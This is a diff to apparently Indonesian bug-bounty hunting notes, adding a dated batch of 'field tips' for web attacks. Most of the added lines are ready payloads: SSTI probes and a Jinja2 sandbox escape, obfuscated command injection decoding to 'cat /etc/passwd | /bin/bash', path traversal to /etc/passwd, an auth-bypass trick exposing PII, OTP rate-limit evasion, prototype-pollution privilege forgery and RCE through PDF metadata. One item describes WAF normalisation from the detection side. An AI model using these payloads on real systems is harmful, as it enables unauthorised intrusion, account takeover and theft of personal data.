@@ -7,6 +7,21 @@ memilih teknik bypass.
 
 Status: terisi (batch manual pertama dari hunt BPS 2026-11-05; overlay flow-abuse 2026-11-14).
 
+## 2026-11-21 — Field tips X batch (SSTI, parser bypass, GTM)
+
+Sumber lengkap + peta fase: `field-tips-2026-11.md`. Skill baru: `hunt-ssti`, `hunt-parser-bypass`.
+
+1. **SSTI recon→RCE** — jangan semprot search bar. High-value sink: email/notification builder (invite subject, signature, campaign body), PDF/invoice/report exporter (billing address, company name, receipt note), legacy SSR/CMS (theme, bio, 404), webhook/workflow formatter (Slack/Jira, CSV header), AI prompt wrapper (Jinja2/Liquid). Recon signal: UI hint "Use {{first_name}} to personalize". Polyglot `${{<%[%'"}}%\`; `{{7*'7'}}`→7777777 = Jinja2, →49 = Twig. Async worker: OOB/time/error oracle, bukan body 202. Jinja2 sandbox: `{{cycler|attr('\x5f\x5finit\x5f\x5f')|...}}` + request-arg pivot `?c=__init__`. Detail: `hunt-ssti`.
+2. **Command injection WAF obfuscation** — `e\c\h\o$IFS-e$IFS'\x63\x61\x74...'|/???/\b**\h` → `echo -e 'cat /etc/passwd' | /bin/bash`; WAF match raw string, shell merekonstruksi. Varian: `c'a't`, `c\at`, `/???/c?t`, `${IFS}`, `$'\x20'`. Detail: `hunt-parser-bypass` §3.
+3. **WAF detection-side** — normalisasi/decode berulang sampai stabil sebelum signature; flag mixed-encoding/escape berulang. Alasan encoding variants masih layak dicoba.
+4. **OTP lockout via email normalization** — limiter hitung string mentah, lookup menormalkan: `victim(1)@`, `victim(x9)@`, `victim+1@`, `v.i.c.t.i.m@`, `VICTIM@` → kuota baru untuk akun sama. Bounded; buktikan counter terpisah. Detail: `hunt-parser-bypass` §4.
+5. **Static-extension 401 bypass** — `/UserInfo.aspx?refID=1` 401 → `?refID=1/.css` 200 + mass PII. Varian `.js/.ico/.png`, `;.css`, `%2e.css`. Verdict: 200 + data ≠ baseline = HIT. Detail: `hunt-parser-bypass` §1.
+6. **`/.&./` traversal** — `/../../etc/passwd` 400 → `/.&./.&./.&./etc/passwd` 200 (Apache). Empirical bypass; uji `%26`, `%2e`, `..;/`, `....//`. Detail: `hunt-parser-bypass` §2.
+7. **SS prototype pollution polyglot** — `{"__proto__":{...},"constructor":{"prototype":{...}}}` dengan `path` (cookie Path), junk key `brutepp`, `isAdmin`/`role`, `sessions[token]` forgery. Dua jalur tulis; filter biasanya hanya blokir satu. Detail: `hunt-parser-bypass` §5, `hunt-nodejs`.
+8. **RCE via PDF metadata** — validasi ekstensi saja; metadata/description/filename masuk PDF engine (Gotenberg). `n-Title":${PDFVersion};${_=qx(id)}` → `uid=1001(...)`. Error-based/blind OOB. Detail: `hunt-parser-bypass` §6.
+9. **GTM recon** — `GTM-XXXXXXX` di HTML → `googletagmanager.com/gtm.js?id=...` → hidden subdomain, path internal, endpoint, kadang secret. Detail: `web2-recon` (GTM), `hunt-source-leak` Phase 8.
+
+
 ## 2026-11-14 — Overlay flow-abuse / source-first (port dari DeepAI)
 
 1. **BTF-12 inline** — jangan hanya ikut alur UI. Endpoint ber-state: batch yang sama berisi fungsi utama + mutasi BTF. Minimum universal BTF-6 (forged state), BTF-7 (cross-account), BTF-12 (unauth) + 1 negative space. Counter `BTF x/12` di `PROBES.md`. Resource: `flow-abuse-and-source-first.md`; checklist M16; hunt-core §0L.
